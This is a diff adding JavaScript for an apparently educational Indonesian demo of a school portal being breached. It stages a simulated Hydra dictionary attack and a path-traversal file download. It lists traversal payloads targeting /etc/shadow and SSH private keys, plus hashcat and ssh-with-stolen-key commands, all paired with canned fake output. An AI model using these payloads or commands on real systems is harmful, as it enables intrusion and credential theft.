+const CREDS = { admin:'password123', guru01:'guru2024', siswa:'123456' };
+const WORDLIST = ['qwerty','letmein','abc123','monkey','superman','batman','dragon','master','sunshine','princess','welcome','login','football','shadow','passw0rd','1234567','password1','admin123','hello123','password123'];
+const FILES = {
+  '../../../etc/passwd':{ label:'/etc/passwd', content:`<span class="r-mu"># /etc/passwd</span>\n<span class="r-r">root</span>:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\n<span class="r-a">admin</span>:x:1000:1000:Admin:/home/admin:/bin/bash\n<span class="r-a">webmaster</span>:x:1001:1001:Web:/home/webmaster:/bin/bash` },
+  '../../../etc/shadow':{ label:'/etc/shadow', content:`<span class="r-mu"># /etc/shadow — SENSITIF</span>\n<span class="r-r">root</span>:<span class="r-a">$6$rounds=5000$salt$hash...</span>:19000:0:99999:7:::\n<span class="r-g">admin</span>:<span class="r-a">$6$R4ndS4lt$9a8f7d6e5c...</span>:19500:0:99999:7:::\n<span class="r-g">webmaster</span>:<span class="r-r">$1$aBcD$xK9mN2pQ7rS...</span>:19200:0:99999:7:::\n\n<span class="r-r">⚠ Hash $1$ (MD5) rentan! Gunakan:</span>\n<span class="r-a">$ hashcat -m 500 hash.txt rockyou.txt</span>` },
+  '../../../etc/hosts':{ label:'/etc/hosts', content:`<span class="r-mu"># /etc/hosts</span>\n127.0.0.1    localhost\n<span class="r-a">192.168.1.10 db-server.sman1.sch.id</span>\n<span class="r-a">192.168.1.20 siakad.sman1.sch.id</span>\n192.168.1.100 web-server.sman1.sch.id` },
+  '../../../home/admin/.ssh/id_rsa':{ label:'/home/admin/.ssh/id_rsa', content:`<span class="r-r">-----BEGIN OPENSSH PRIVATE KEY-----</span>\n<span class="r-a">b3BlbnNzaC1rZXktdjEAAAAA [DEMO CONTENT]</span>\n<span class="r-a">AAABAQC3PmzRxyz1234567890abcdef...</span>\n<span class="r-r">-----END OPENSSH PRIVATE KEY-----</span>\n\n<span class="r-r">⚠ KRITIS: SSH private key bocor!</span>\n<span class="r-g">$ chmod 600 id_rsa && ssh -i id_rsa admin@192.168.1.100</span>` },
+  '../../../var/log/auth.log':{ label:'/var/log/auth.log', content:`Nov 14 10:31:02 sshd: <span class="r-g">Accepted password for admin from 10.0.0.5</span>\nNov 14 10:32:08 sshd: <span class="r-r">Failed password for root from 192.168.1.50</span>\nNov 14 10:32:09 sshd: <span class="r-r">Failed password for admin from 192.168.1.50</span>\n<span class="r-a">Nov 14 10:32:12 sshd: POSSIBLE BREAK-IN ATTEMPT from 192.168.1.50!</span>\nNov 14 10:32:15 sshd: <span class="r-g">Accepted password for admin from 192.168.1.50</span>` },
+  '../../../proc/version':{ label:'/proc/version', content:`Linux version 5.15.0-91-generic (gcc 11.4.0)\n\n<span class="r-a">Cek privilege escalation:</span>\n<span class="r-r">CVE-2023-32629  LOCAL PRIV ESC — CRITICAL (9.8)</span>\n<span class="r-a">CVE-2023-2640   LOCAL PRIV ESC — HIGH (7.8)</span>` }
+};
+let currentUser='';
+
+function doLogin(){
+  const u=document.getElementById('inp-user').value.trim();
+  const p=document.getElementById('inp-pass').value.trim();
+  const iu=document.getElementById('inp-user'),ip=document.getElementById('inp-pass');
+  const al=document.getElementById('login-alert');
+  iu.classList.remove('is-invalid','is-valid'); ip.classList.remove('is-invalid','is-valid');
+  if(CREDS[u]&&CREDS[u]===p){
+    iu.classList.add('is-valid'); ip.classList.add('is-valid');
+    currentUser=u;
+    setTimeout(()=>{showPage('dashboard');renderDashboard();},500);
+  } else {
+    iu.classList.add('is-invalid'); ip.classList.add('is-invalid');
+    document.getElementById('alert-msg').textContent=`NIP/NIS atau kata sandi salah untuk akun "${u}".`;
+    al.classList.add('show');
+    setTimeout(()=>{al.classList.remove('show');iu.classList.remove('is-invalid');ip.classList.remove('is-invalid');},3500);
+  }
+}
+
+function doLogout(){
+  showPage('login');
+  document.getElementById('inp-pass').value='';
+  ['is-valid','is-invalid'].forEach(c=>{
+    document.getElementById('inp-user').classList.remove(c);
+    document.getElementById('inp-pass').classList.remove(c);
+  });
+  document.getElementById('bf-box').classList.remove('show');
+  document.getElementById('iis-widget').style.display='none';
+  document.getElementById('ticker').classList.remove('show');
+  const btn=document.getElementById('btn-bf');
+  btn.disabled=false;
+}
+
+function startBF(){
+  const btn=document.getElementById('btn-bf'); btn.disabled=true;
+  document.getElementById('ticker').classList.add('show');
+  document.getElementById('iis-widget').style.display='block';
+  document.getElementById('bf-box').classList.add('show');
+  const logEl=document.getElementById('bf-log'),fillEl=document.getElementById('bf-fill'),textEl=document.getElementById('bf-text'),iisEl=document.getElementById('iis-body');
+  logEl.innerHTML='';
+  addLine(`<span class="bfl-ts">[HYDRA]</span> Target: http://192.168.1.100/login | user: admin`,logEl);
+  addLine(`<span class="bfl-ts">[HYDRA]</span> Dictionary attack — 20 password...`,logEl);
+  let i=0;
+  const iv=setInterval(()=>{
+    if(i>=WORDLIST.length){clearInterval(iv);return;}
+    const pw=WORDLIST[i],win=pw==='password123',ts=new Date().toLocaleTimeString();
+    if(win){
+      addLine(`<span class="bfl-ts">${ts}</span> <span class="bfl-u">admin</span>:<span class="bfl-p">${pw}</span> — <span class="bfl-ok">✓ BERHASIL</span>`,logEl);
+      addIIS(`<span class="il-ts">${ts}</span> <span class="il-ip-a">192.168.1.50</span> <span class="il-verb">POST</span> <span class="il-path">/login</span> <span class="il-200">200</span> <span class="il-ua-a">Hydra/9.4</span>`,iisEl);
+      clearInterval(iv);
+      fillEl.style.width='100%'; fillEl.style.background='#15803d';
+      textEl.textContent='✓ Password ditemukan: password123'; textEl.style.color='#15803d';
+      document.getElementById('inp-pass').value='password123';
+      document.getElementById('inp-user').classList.add('is-valid');
+      document.getElementById('inp-pass').classList.add('is-valid');
+      currentUser='admin';
+      setTimeout(()=>{showPage('dashboard');renderDashboard();},1800);
+    } else {
+      addLine(`<span class="bfl-ts">${ts}</span> <span class="bfl-u">admin</span>:<span class="bfl-p">${pw}</span> — <span class="bfl-fail">✗ Gagal</span>`,logEl);
+      addIIS(`<span class="il-ts">${ts}</span> <span class="il-ip-a">192.168.1.50</span> <span class="il-verb">POST</span> <span class="il-path">/login</span> <span class="il-401">401</span> <span class="il-ua-a">Hydra/9.4</span>`,iisEl);
+      fillEl.style.width=(((i+1)/WORDLIST.length)*100)+'%';
+      textEl.textContent=`${i+1} / ${WORDLIST.length} percobaan`;
+    }
+    i++;
+  },175);
+}
+function addLine(html,el){const d=document.createElement('div');d.innerHTML=html;el.appendChild(d);el.scrollTop=el.scrollHeight;}
+function addIIS(html,el){const d=document.createElement('div');d.className='iis-line';d.innerHTML=html;el.appendChild(d);el.scrollTop=el.scrollHeight;}
+
+function showPage(id){document.querySelectorAll('.page').forEach(p=>p.classList.remove('active'));document.getElementById('page-'+id).classList.add('active');}
+function goDashboard(){showPage('dashboard');renderDashboard();}
+function goDir(){showPage('directory');renderDir();}
+
+function renderDashboard(){
+  const now=new Date();
+  document.getElementById('dash-tgl').textContent=now.toLocaleDateString('id-ID',{weekday:'long',day:'numeric',month:'long',year:'numeric'});
+  document.getElementById('dash-un').textContent=currentUser;
+  document.getElementById('dash-av').textContent=currentUser[0].toUpperCase();
+  document.getElementById('dash-main').innerHTML=`
+  <div class="fade-in">
+    <div style="background:#eff6ff;border:1px solid #bfdbfe;border-left:4px solid var(--biru);border-radius:4px;padding:.7rem 1rem;margin-bottom:1.4rem;font-size:.78rem;color:#1e3a5f;line-height:1.65">
+      Selamat datang, <strong>${currentUser}</strong>. Login berhasil pada ${now.toLocaleString('id-ID')}. Sesi berakhir otomatis setelah 120 menit tidak aktif.
+    </div>
+    <div class="stat-grid" style="margin-bottom:1.4rem">
+      <div class="stat-item"><div class="si-ico">👨‍🎓</div><div class="si-label">Siswa Aktif</div><div class="si-val">1.248</div><div class="si-note netral">T.A. 2024/2025</div></div>
+      <div class="stat-item"><div class="si-ico">👩‍🏫</div><div class="si-label">Guru &amp; Staf</div><div class="si-val">87</div><div class="si-note netral">Termasuk GTT</div></div>
+      <div class="stat-item"><div class="si-ico">⚠️</div><div class="si-label">Login Gagal (24j)</div><div class="si-val" style="color:var(--merah-alert)">247</div><div class="si-note naik">↑ Lonjakan tidak wajar</div></div>
+      <div class="stat-item"><div class="si-ico">📢</div><div class="si-label">Pengumuman</div><div class="si-val">6</div><div class="si-note netral">2 belum dibaca</div></div>
+    </div>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:1.4rem;margin-bottom:1.4rem">
+      <div>
+        <div class="sec-title">📢 Pengumuman Terbaru</div>
+        <div class="card"><div class="card-body p0"><div style="padding:.4rem .8rem">
+          ${[['14','Nov','Ujian Tengah Semester Ganjil 2024/2025','Kurikulum SMAN 1 · 2 jam lalu'],['13','Nov','Jadwal Remedial Matematika Kelas XI','Guru MTK · Kemarin'],['10','Nov','Rapat Orang Tua Siswa Kelas XII','Kesiswaan · 4 hari lalu'],['08','Nov','Libur Peringatan Hari Pahlawan','Kepala Sekolah · 6 hari lalu']].map(([d,m,j,meta])=>`
+          <div class="peng-item">
+            <div class="peng-date"><span class="day">${d}</span>${m}</div>
+            <div><div class="peng-title">${j}</div><div class="peng-meta">${meta}</div></div>
+          </div>`).join('')}
+        </div></div></div>
+      </div>
+      <div>
+        <div class="sec-title">📅 Jadwal Hari Ini</div>
+        <div class="card"><div class="card-body">
+          ${[['07.00–08.30','ipa','Fisika','Bpk. Hendra S., S.Pd','Lab IPA'],['08.30–10.00','mtk','Matematika','Ibu Sari W., M.Pd','R.12'],['10.15–11.45','bhs','Bahasa Indonesia','Ibu Dewi R., S.Pd','R.12'],['11.45–13.15','ips','Sejarah Indonesia','Bpk. Ahmad M., M.Pd','R.08'],['13.45–15.15','tik','Informatika','Bpk. Rizky A., S.Kom','Lab TIK']].map(([w,c,mp,g,r])=>`
+          <div class="jadwal-item ${c}">
+            <div class="jadwal-waktu">${w}</div>
+            <div><div class="jadwal-mapel">${mp}</div><div class="jadwal-guru">${g}</div></div>
+            <div class="jadwal-ruang">${r}</div>
+          </div>`).join('')}
+        </div></div>
+      </div>
+    </div>
+    <div class="sec-title">🖥️ Log Akses Server — IIS/10.0 Windows Server 2022</div>
+    <div class="syslog-card">
+      <div class="syslog-head">
+        <span class="syslog-title">C:\\inetpub\\logs\\W3SVC1\\u_ex241114.log</span>
+        <span class="syslog-live">LIVE</span>
+      </div>
+      <div class="syslog-body">
+<span class="sl-ts">10:31:01</span> <span class="sl-ip">10.0.0.15</span>      <span class="sl-verb">GET</span>  <span class="sl-path">/login</span>      <span class="sl-200">200</span>  <span class="sl-ua">Mozilla/5.0 (Windows NT 10.0)</span>
+<span class="sl-ts">10:31:44</span> <span class="sl-ip">10.0.0.22</span>      <span class="sl-verb">GET</span>  <span class="sl-path">/dashboard</span>  <span class="sl-200">200</span>  <span class="sl-ua">Mozilla/5.0 (Windows NT 10.0)</span>
+<span class="sl-ts">10:32:08</span> <span class="sl-ipr">192.168.1.50</span>   <span class="sl-verb">POST</span> <span class="sl-path">/login</span>      <span class="sl-401">401</span>  <span class="sl-warn">Hydra/9.4 (Kali Linux)</span>
+<span class="sl-ts">10:32:09</span> <span class="sl-ipr">192.168.1.50</span>   <span class="sl-verb">POST</span> <span class="sl-path">/login</span>      <span class="sl-401">401</span>  <span class="sl-warn">Hydra/9.4 (Kali Linux)</span>
+<span class="sl-ts">10:32:10</span> <span class="sl-ipr">192.168.1.50</span>   <span class="sl-verb">POST</span> <span class="sl-path">/login</span>      <span class="sl-401">401</span>  <span class="sl-warn">Hydra/9.4 (Kali Linux)</span>
+<span class="sl-ts">10:32:12</span> <span class="sl-ipr">192.168.1.50</span>   <span class="sl-verb">POST</span> <span class="sl-path">/login</span>      <span class="sl-200 sl-warn">200 ← PASSWORD CRACKED: admin:password123</span>
+<span class="sl-ts">10:32:15</span> <span class="sl-ip">192.168.1.50</span>    <span class="sl-verb">GET</span>  <span class="sl-path">/dashboard</span>  <span class="sl-200">200</span>  <span class="sl-warn">Hydra/9.4 (Kali Linux)</span>
+      </div>
+    </div>
+    <div style="margin-top:1.3rem">
+      <button onclick="goDir()" style="padding:.62rem 1.4rem;background:var(--biru);color:#fff;border:none;border-radius:4px;cursor:pointer;font-family:var(--font);font-size:.8rem;font-weight:600" onmouseover="this.style.background='var(--biru-mid)'" onmouseout="this.style.background='var(--biru)'">
+        Buka Manajemen Dokumen →
+      </button>
+    </div>
+  </div>`;
+}
+
+function renderDir(){
+  document.getElementById('dir-un').textContent=currentUser;
+  document.getElementById('dir-av').textContent=currentUser[0].toUpperCase();
+  document.getElementById('dir-main').innerHTML=`
+  <div class="fade-in">
+    <div class="sec-title">📁 Manajemen Dokumen Sekolah</div>
+    <div class="vuln-note">
+      <strong>⚠ Celah Keamanan: CWE-22 — Path Traversal</strong>
+      Fitur unduh dokumen menggunakan parameter <code>?path=</code> yang tidak disanitasi. Penyerang dari Kali Linux (192.168.1.50) mengirim permintaan <strong>curl</strong> dengan urutan <code>../</code> untuk keluar dari direktori web dan membaca file sistem sensitif di server Windows.
+    </div>
+    <div class="sec-title" style="font-size:.82rem">⚡ Payload Serangan — dari Kali Linux</div>
+    <div class="payload-list">
+      ${[['STEP 01','Enumerasi User Sistem','../../../etc/passwd'],['STEP 02','Ambil Hash Password','../../../etc/shadow'],['STEP 03','Curi SSH Private Key','../../../home/admin/.ssh/id_rsa'],['STEP 04','Baca Log Autentikasi','../../../var/log/auth.log'],['STEP 05','Info Kernel (Priv Esc)','../../../proc/version'],['STEP 06','Peta Jaringan Internal','../../../etc/hosts']].map(([n,t,pl],i)=>`
+      <div class="pl-item" id="pi-${i}" onclick="traverseFile('${pl}')">
+        <span class="pl-num">${n}</span>
+        <span class="pl-title">${t}</span>
+        <span class="pl-payload">?path=${pl}</span>
+        <span style="color:var(--teks-abu);font-size:.75rem">›</span>
+      </div>`).join('')}
+    </div>
+    <div class="sec-title" style="font-size:.82rem">📂 Direktori: /var/www/siakad/uploads/</div>
+    <div class="card" style="margin-bottom:1.4rem">
+      <div class="card-head">
+        <div class="fm-path-bar">http://192.168.1.100/dokumen?path=<span class="fmp-vuln" id="fm-path">uploads/</span></div>
+      </div>
+      <div>
+        <div class="fm-head"><span>Nama File</span><span>Ukuran</span><span>Terakhir Diubah</span><span>Hak Akses</span></div>
+        <div class="fm-row" onclick="traverseFile('../')">
+          <div class="fm-name">📂 .. (naik satu level)</div><div class="fm-size">—</div><div class="fm-date">—</div><div class="fm-perm perm-ok">drwxr-xr-x</div>
+        </div>
+        <div class="fm-row"><div class="fm-name">📄 Laporan-Q3-2024.pdf</div><div class="fm-size">2.4 MB</div><div class="fm-date">10 Nov 2024</div><div class="fm-perm perm-ok">-rw-r--r--</div></div>
+        <div class="fm-row"><div class="fm-name">📊 RKAS-2024-2025.xlsx</div><div class="fm-size">890 KB</div><div class="fm-date">08 Nov 2024</div><div class="fm-perm perm-ok">-rw-r--r--</div></div>
+        <div class="fm-row"><div class="fm-name">📝 SK-Kepala-Sekolah.docx</div><div class="fm-size">124 KB</div><div class="fm-date">05 Nov 2024</div><div class="fm-perm perm-ok">-rw-r--r--</div></div>
+        <div class="fm-row traversed" id="fm-tr" style="display:none">
+          <div class="fm-name warn">⚠️ <span id="fm-tr-name">...</span></div>
+          <div class="fm-size" style="color:#dc2626">TEREKSPOS</div>
+          <div class="fm-date" style="color:#dc2626">Baru saja</div>
+          <div class="fm-perm perm-bad" id="fm-tr-perm">-rw-r-----</div>
+        </div>
+      </div>
+    </div>
+    <div class="sec-title" style="font-size:.82rem">💻 HTTP Request Simulator — Kali Linux → Windows Server</div>
+    <div class="term-card">
+      <div class="term-head">
+        <div class="term-title">🐉 curl — Kali Linux <span class="term-src">192.168.1.50</span></div>
+        <span style="font-family:var(--mono);font-size:.6rem;color:#475569">→ Target: 192.168.1.100 (IIS Windows Server)</span>
+      </div>
+      <div class="term-cmd">
+        <span class="term-prompt">$ curl "http://192.168.1.100/dokumen?path=</span>
+        <input class="term-input" id="tp-in" placeholder="../../../etc/passwd" onkeydown="if(event.key==='Enter')runTraversal()">
+        <span class="term-prompt">"</span>
+        <button class="term-send" onclick="runTraversal()">SEND ▶</button>
+      </div>
+      <div class="term-out" id="tp-out"><span class="r-mu"># Pilih payload di atas atau ketik manual, lalu tekan SEND</span></div>
+    </div>
+  </div>`;
+}
+
+function traverseFile(payload){
+  const fmp=document.getElementById('fm-path'); if(fmp)fmp.textContent=payload;
+  const inp=document.getElementById('tp-in'); if(inp)inp.value=payload;
+  const tr=document.getElementById('fm-tr');
+  if(tr){tr.style.display='grid';document.getElementById('fm-tr-name').textContent=FILES[payload]?.label||payload;document.getElementById('fm-tr-perm').textContent=payload.includes('shadow')?'-rw-r----- (root only!)':'-rw-r--r--';}
+  document.querySelectorAll('.pl-item').forEach(c=>c.classList.remove('active'));
+  runWith(payload);
+}
+function runTraversal(){traverseFile(document.getElementById('tp-in').value.trim()||'../../../etc/passwd');}
+function runWith(payload){
+  const out=document.getElementById('tp-out'); if(!out)return;
+  const ts=new Date().toLocaleTimeString(),fd=FILES[payload];
+  let h=`<span class="r-mu"># [${ts}] 192.168.1.50 (Kali) → 192.168.1.100 (Windows Server)\n</span>`;
+  h+=`<span class="r-bl">$ curl "http://192.168.1.100/dokumen?path=${payload}"</span>\n\n`;
+  if(fd){
+    h+=`<span class="r-h">HTTP/1.1 200 OK</span>\n<span class="r-hd">Server: Microsoft-IIS/10.0\nContent-Type: text/plain</span>\n\n`;
+    h+=`<span class="r-mu">─── RESPONSE: ${fd.label} ───</span>\n${fd.content}`;
+    h+=`\n\n<span class="r-a">⚠ File sistem bocor akibat parameter tidak disanitasi.</span>`;
+  } else {
+    h+=`<span class="r-h">HTTP/1.1 200 OK</span>\n\n<span class="r-mu">[Path tidak ada di dataset demo]</span>`;
+  }
+  out.innerHTML=h;
+  out.closest('.term-card')?.scrollIntoView({behavior:'smooth',block:'nearest'});
+}
+</script>
+</body>
+</html>
